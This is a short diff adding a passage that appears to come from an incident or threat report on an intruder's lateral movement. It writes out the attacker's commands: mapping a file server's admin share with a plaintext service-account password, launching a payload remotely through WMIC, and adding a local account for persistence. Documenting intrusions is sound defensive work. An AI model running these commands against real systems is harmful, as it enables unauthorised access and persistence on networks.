@@ -1,0 +1,4 @@
+Lateral movement. The actor mapped the admin share of the file server with
+net.exe use \\10.20.0.15\ADMIN$ /user:CORP\svc_sql Summer2026 and then started a
+payload remotely: wmic.exe /node:10.20.0.15 process call create "C:\Windows\Temp\svc.exe".
+A local account was created for persistence (net user support_tmp Pa55word! /add).
